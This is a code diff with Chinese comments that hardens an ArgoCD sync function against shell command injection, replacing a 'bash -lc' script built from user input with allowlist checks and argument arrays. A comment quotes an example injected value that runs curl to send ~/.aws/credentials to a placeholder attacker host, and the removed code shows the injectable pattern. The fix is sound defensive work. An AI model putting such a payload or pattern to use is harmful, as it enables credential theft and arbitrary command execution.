@@ -248,18 +248,38 @@ export async function listArgoApps(context) {
   });
 }
 
-/** 触发 ArgoCD 同步（优先走本地 argocd CLI，回退到 argocd-server exec） */
+/**
+ * 触发 ArgoCD 同步（优先走本地 argocd CLI，回退到 argocd-server exec）
+ *
+ * 安全：app / context 全部经过白名单校验，且用 execFile 传参数数组，
+ * 绝不拼接进 `bash -lc` 的 shell 脚本 —— 否则请求体里的
+ * `app: "x; curl attacker.tld/$(cat ~/.aws/credentials)"` 就能在 WSL 中执行任意命令。
+ */
 export async function syncArgoApp(context, app) {
-  const script = `
-    argocd app sync ${app} 2>/dev/null && exit 0
-    kubectl --context ${context} -n argocd exec deploy/argocd-server -- \
-      argocd app sync ${app} --grpc-web 2>&1
-  `.trim();
-  const { code, stdout, stderr } = await wslExec(['bash', '-lc', script], { timeout: 60000 });
+  const ctx = assertSafeToken(context, 'context');
+  const appName = assertSafeToken(app, 'app');
+
+  // 1) 优先：本地 argocd CLI（参数数组，无 shell）
+  const local = await wslExec(['argocd', 'app', 'sync', appName], { timeout: 60000 });
+  if (local.code === 0) {
+    return {
+      ok: true,
+      output: (local.stdout || '').trim().slice(0, 1200),
+      error: '',
+    };
+  }
+
+  // 2) 回退：kubectl exec 进 argocd-server 用 --grpc-web 同步（同样是参数数组）
+  const viaServer = await wslExec([
+    'kubectl', '--context', ctx, '-n', 'argocd',
+    'exec', 'deploy/argocd-server', '--',
+    'argocd', 'app', 'sync', appName, '--grpc-web',
+  ], { timeout: 60000 });
+
   return {
-    ok: code === 0,
-    output: (stdout || '').trim().slice(0, 1200),
-    error: (stderr || '').trim().slice(0, 400),
+    ok: viaServer.code === 0,
+    output: (viaServer.stdout || '').trim().slice(0, 1200),
+    error: (viaServer.stderr || local.stderr || '').trim().slice(0, 400),
   };
 }
 
